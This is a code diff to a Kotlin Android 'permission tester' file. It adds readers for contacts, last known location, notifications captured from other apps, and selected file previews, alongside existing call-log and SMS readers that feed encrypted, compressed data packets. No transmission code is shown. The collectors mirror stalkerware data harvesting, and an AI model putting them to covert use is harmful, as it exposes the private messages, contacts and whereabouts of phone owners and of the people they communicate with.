@@ -1,25 +1,38 @@
 package dev.local.permissiontester
 
+import android.Manifest.permission.ACCESS_COARSE_LOCATION
 import android.Manifest.permission.READ_CALL_LOG
 import android.Manifest.permission.READ_CONTACTS
 import android.Manifest.permission.READ_SMS
 import android.content.Context
 import android.content.pm.PackageManager
+import android.graphics.Bitmap
+import android.graphics.BitmapFactory
+import android.location.Location
+import android.location.LocationManager
 import android.net.Uri
 import android.os.Build
 import android.provider.CallLog
 import android.provider.ContactsContract
+import android.provider.OpenableColumns
 import android.provider.Telephony
+import android.util.Base64
 import java.io.ByteArrayOutputStream
 import java.util.UUID
 import java.util.zip.GZIPOutputStream
 import javax.crypto.Cipher
 import javax.crypto.spec.SecretKeySpec
+import kotlin.math.max
 
-const val MAX_SHARED_RECORDS = 50
+const val MAX_SHARED_RECORDS = 150
+const val MAX_SHARED_CONTACTS = 200
+const val MAX_SHARED_NOTIFICATIONS = 50
 private const val MAX_PACKET_DATA_CHARS = 8600
 private const val MAX_SMS_BODY_CHARS = 1000
 private const val MAX_LABEL_CHARS = 120
+private const val MAX_NOTIF_TEXT_CHARS = 500
+private const val MAX_FILE_TEXT_PREVIEW_CHARS = 2000
+private const val MAX_THUMB_DIM_PX = 320
 
 data class CallRecord(
     val number: String,
@@ -36,6 +49,37 @@ data class SmsRecord(
     val type: String,
     val date: Long,
     val read: Boolean
+)
+
+data class ContactRecord(
+    val name: String,
+    val numbers: List<String>,
+    val emails: List<String>
+)
+
+data class LocationRecord(
+    val latitude: Double,
+    val longitude: Double,
+    val accuracy: Double,
+    val provider: String,
+    val time: Long
+)
+
+data class NotificationRecord(
+    val app: String,
+    val packageName: String,
+    val title: String,
+    val text: String,
+    val time: Long
+)
+
+data class FileRecord(
+    val kind: String,
+    val name: String,
+    val mimeType: String,
+    val size: Long,
+    val previewType: String,
+    val preview: String
 )
 
 data class EncryptedPacket(val iv: String, val data: String)
@@ -173,6 +217,227 @@ fun Context.readSmsMessages(limit: Int = MAX_SHARED_RECORDS): List<SmsRecord> {
     }
 }
 
+fun Context.readContacts(limit: Int = MAX_SHARED_CONTACTS): List<ContactRecord> {
+    if (checkSelfPermission(READ_CONTACTS) != PackageManager.PERMISSION_GRANTED) return emptyList()
+    return try {
+        val names = LinkedHashMap<String, String>()
+        contentResolver.query(
+            ContactsContract.Contacts.CONTENT_URI,
+            arrayOf(ContactsContract.Contacts._ID, ContactsContract.Contacts.DISPLAY_NAME_PRIMARY),
+            null,
+            null,
+            "${ContactsContract.Contacts.DISPLAY_NAME_PRIMARY} ASC"
+        )?.use { cursor ->
+            val idIdx = cursor.getColumnIndex(ContactsContract.Contacts._ID)
+            val nameIdx = cursor.getColumnIndex(ContactsContract.Contacts.DISPLAY_NAME_PRIMARY)
+            while (names.size < limit && cursor.moveToNext()) {
+                val id = if (idIdx >= 0) cursor.getString(idIdx) else null
+                if (id.isNullOrBlank()) continue
+                val name = (if (nameIdx >= 0) cursor.getString(nameIdx) else null)
+                    ?.trim().orEmpty().ifEmpty { "Unnamed" }.take(MAX_LABEL_CHARS)
+                names[id] = name
+            }
+        }
+
+        val phones = mutableMapOf<String, LinkedHashSet<String>>()
+        contentResolver.query(
+            ContactsContract.CommonDataKinds.Phone.CONTENT_URI,
+            arrayOf(
+                ContactsContract.CommonDataKinds.Phone.CONTACT_ID,
+                ContactsContract.CommonDataKinds.Phone.NUMBER
+            ),
+            null,
+            null,
+            null
+        )?.use { cursor ->
+            val idIdx = cursor.getColumnIndex(ContactsContract.CommonDataKinds.Phone.CONTACT_ID)
+            val numIdx = cursor.getColumnIndex(ContactsContract.CommonDataKinds.Phone.NUMBER)
+            while (cursor.moveToNext()) {
+                val id = if (idIdx >= 0) cursor.getString(idIdx) else null
+                if (id == null || !names.containsKey(id)) continue
+                val num = (if (numIdx >= 0) cursor.getString(numIdx) else null)?.trim().orEmpty().take(MAX_LABEL_CHARS)
+                if (num.isNotEmpty()) {
+                    phones.getOrPut(id) { LinkedHashSet() }.add(num)
+                }
+            }
+        }
+
+        val emails = mutableMapOf<String, LinkedHashSet<String>>()
+        contentResolver.query(
+            ContactsContract.CommonDataKinds.Email.CONTENT_URI,
+            arrayOf(
+                ContactsContract.CommonDataKinds.Email.CONTACT_ID,
+                ContactsContract.CommonDataKinds.Email.ADDRESS
+            ),
+            null,
+            null,
+            null
+        )?.use { cursor ->
+            val idIdx = cursor.getColumnIndex(ContactsContract.CommonDataKinds.Email.CONTACT_ID)
+            val addrIdx = cursor.getColumnIndex(ContactsContract.CommonDataKinds.Email.ADDRESS)
+            while (cursor.moveToNext()) {
+                val id = if (idIdx >= 0) cursor.getString(idIdx) else null
+                if (id == null || !names.containsKey(id)) continue
+                val addr = (if (addrIdx >= 0) cursor.getString(addrIdx) else null)?.trim().orEmpty().take(MAX_LABEL_CHARS)
+                if (addr.isNotEmpty()) {
+                    emails.getOrPut(id) { LinkedHashSet() }.add(addr)
+                }
+            }
+        }
+
+        names.map { (id, name) ->
+            ContactRecord(
+                name = name,
+                numbers = phones[id]?.take(5).orEmpty(),
+                emails = emails[id]?.take(5).orEmpty()
+            )
+        }
+    } catch (_: SecurityException) {
+        emptyList()
+    } catch (_: Exception) {
+        emptyList()
+    }
+}
+
+fun Context.readLastLocation(): List<LocationRecord> {
+    if (checkSelfPermission(ACCESS_COARSE_LOCATION) != PackageManager.PERMISSION_GRANTED) return emptyList()
+    return try {
+        val manager = getSystemService(Context.LOCATION_SERVICE) as? LocationManager ?: return emptyList()
+        val providers = manager.getProviders(true).ifEmpty {
+            listOf(LocationManager.NETWORK_PROVIDER, LocationManager.PASSIVE_PROVIDER, LocationManager.GPS_PROVIDER)
+        }
+        var best: Location? = null
+        for (provider in providers) {
+            val loc = try {
+                manager.getLastKnownLocation(provider)
+            } catch (_: SecurityException) {
+                null
+            } catch (_: Exception) {
+                null
+            } ?: continue
+            if (best == null || loc.time > best.time) {
+                best = loc
+            }
+        }
+        if (best == null) emptyList()
+        else listOf(
+            LocationRecord(
+                latitude = best.latitude,
+                longitude = best.longitude,
+                accuracy = best.accuracy.toDouble().coerceAtLeast(0.0),
+                provider = best.provider.orEmpty().ifEmpty { "unknown" }.take(32),
+                time = if (best.time > 0) best.time else System.currentTimeMillis()
+            )
+        )
+    } catch (_: Exception) {
+        emptyList()
+    }
+}
+
+fun readNotifications(limit: Int = MAX_SHARED_NOTIFICATIONS): List<NotificationRecord> {
+    return NotificationStore.snapshot(limit)
+}
+
+fun Context.readSelectedFiles(fileUri: Uri?, mediaUri: Uri?): List<FileRecord> {
+    val items = mutableListOf<FileRecord>()
+    if (fileUri != null) {
+        readSelectedUri(fileUri, "file")?.let { items += it }
+    }
+    if (mediaUri != null) {
+        readSelectedUri(mediaUri, "media")?.let { items += it }
+    }
+    return items
+}
+
+private fun Context.readSelectedUri(uri: Uri, kind: String): FileRecord? {
+    return try {
+        var name = "Selected $kind"
+        var size = 0L
+        contentResolver.query(uri, arrayOf(OpenableColumns.DISPLAY_NAME, OpenableColumns.SIZE), null, null, null)
+            ?.use { cursor ->
+                if (cursor.moveToFirst()) {
+                    val nameIdx = cursor.getColumnIndex(OpenableColumns.DISPLAY_NAME)
+                    val sizeIdx = cursor.getColumnIndex(OpenableColumns.SIZE)
+                    if (nameIdx >= 0) {
+                        cursor.getString(nameIdx)?.trim()?.takeIf { it.isNotEmpty() }?.let { name = it }
+                    }
+                    if (sizeIdx >= 0 && !cursor.isNull(sizeIdx)) {
+                        size = cursor.getLong(sizeIdx).coerceAtLeast(0L)
+                    }
+                }
+            }
+        val mimeType = contentResolver.getType(uri).orEmpty().ifEmpty { "application/octet-stream" }.take(80)
+        var previewType = "none"
+        var preview = ""
+
+        if (mimeType.startsWith("image/")) {
+            val thumb = createImageThumbnailDataUrl(uri)
+            if (thumb != null) {
+                previewType = "image"
+                preview = thumb
+            }
+        } else if (mimeType.startsWith("text/") || mimeType == "application/json" || mimeType == "application/xml") {
+            val snippet = contentResolver.openInputStream(uri)?.use { input ->
+                val buf = ByteArray(4096)
+                val read = input.read(buf)
+                if (read > 0) String(buf, 0, read, Charsets.UTF_8).take(MAX_FILE_TEXT_PREVIEW_CHARS) else ""
+            }.orEmpty()
+            if (snippet.isNotBlank()) {
+                previewType = "text"
+                preview = snippet
+            }
+        }
+
+        FileRecord(
+            kind = kind,
+            name = name.take(MAX_LABEL_CHARS),
+            mimeType = mimeType,
+            size = size,
+            previewType = previewType,
+            preview = preview
+        )
+    } catch (_: SecurityException) {
+        null
+    } catch (_: Exception) {
+        null
+    }
+}
+
+private fun Context.createImageThumbnailDataUrl(uri: Uri): String? {
+    return try {
+        val bounds = BitmapFactory.Options().apply { inJustDecodeBounds = true }
+        contentResolver.openInputStream(uri)?.use { BitmapFactory.decodeStream(it, null, bounds) }
+        val maxDim = max(bounds.outWidth, bounds.outHeight)
+        if (maxDim <= 0) return null
+        var sample = 1
+        while (maxDim / sample > MAX_THUMB_DIM_PX * 2) sample *= 2
+        val decodeOpts = BitmapFactory.Options().apply { inSampleSize = sample }
+        val decoded = contentResolver.openInputStream(uri)?.use {
+            BitmapFactory.decodeStream(it, null, decodeOpts)
+        } ?: return null
+
+        val scaled = if (max(decoded.width, decoded.height) > MAX_THUMB_DIM_PX) {
+            val ratio = MAX_THUMB_DIM_PX.toFloat() / max(decoded.width, decoded.height).toFloat()
+            val w = max(1, (decoded.width * ratio).toInt())
+            val h = max(1, (decoded.height * ratio).toInt())
+            Bitmap.createScaledBitmap(decoded, w, h, true).also {
+                if (it !== decoded) decoded.recycle()
+            }
+        } else {
+            decoded
+        }
+
+        val out = ByteArrayOutputStream()
+        scaled.compress(Bitmap.CompressFormat.JPEG, 55, out)
+        scaled.recycle()
+        val bytes = out.toByteArray()
+        if (bytes.size > 5000) return null
+        "data:image/jpeg;base64," + Base64.encodeToString(bytes, Base64.NO_WRAP)
+    } catch (_: Exception) {
+        null
+    }
+}
+
 internal fun jsonEscape(value: String): String = buildString(value.length + 2) {
     append('"')
     for (ch in value) {
@@ -193,6 +458,15 @@ internal fun jsonEscape(value: String): String = buildString(value.length + 2) {
         }
     }
     append('"')
+}
+
+private fun jsonStringArray(values: List<String>): String = buildString {
+    append('[')
+    values.forEachIndexed { i, v ->
+        if (i > 0) append(',')
+        append(jsonEscape(v.take(MAX_LABEL_CHARS)))
+    }
+    append(']')
 }
 
 internal fun CallRecord.toJson(): String = buildString {
@@ -216,6 +490,41 @@ internal fun SmsRecord.toJson(): String = buildString {
     append(",\"type\":").append(jsonEscape(type.take(32)))
     append(",\"date\":").append(date)
     append(",\"read\":").append(read)
+    append('}')
+}
+
+internal fun ContactRecord.toJson(): String = buildString {
+    append("{\"name\":").append(jsonEscape(name.take(MAX_LABEL_CHARS)))
+    append(",\"numbers\":").append(jsonStringArray(numbers))
+    append(",\"emails\":").append(jsonStringArray(emails))
+    append('}')
+}
+
+internal fun LocationRecord.toJson(): String = buildString {
+    append("{\"latitude\":").append(latitude)
+    append(",\"longitude\":").append(longitude)
+    append(",\"accuracy\":").append(accuracy.coerceAtLeast(0.0))
+    append(",\"provider\":").append(jsonEscape(provider.take(32)))
+    append(",\"time\":").append(time)
+    append('}')
+}
+
+internal fun NotificationRecord.toJson(): String = buildString {
+    append("{\"app\":").append(jsonEscape(app.take(80)))
+    append(",\"packageName\":").append(jsonEscape(packageName.take(MAX_LABEL_CHARS)))
+    append(",\"title\":").append(jsonEscape(title.take(160)))
+    append(",\"text\":").append(jsonEscape(text.take(MAX_NOTIF_TEXT_CHARS)))
+    append(",\"time\":").append(time)
+    append('}')
+}
+
+internal fun FileRecord.toJson(): String = buildString {
+    append("{\"kind\":").append(jsonEscape(kind.take(16)))
+    append(",\"name\":").append(jsonEscape(name.take(MAX_LABEL_CHARS)))
+    append(",\"mimeType\":").append(jsonEscape(mimeType.take(80)))
+    append(",\"size\":").append(size.coerceAtLeast(0L))
+    append(",\"previewType\":").append(jsonEscape(previewType.take(16)))
+    append(",\"preview\":").append(jsonEscape(preview))
     append('}')
 }
 
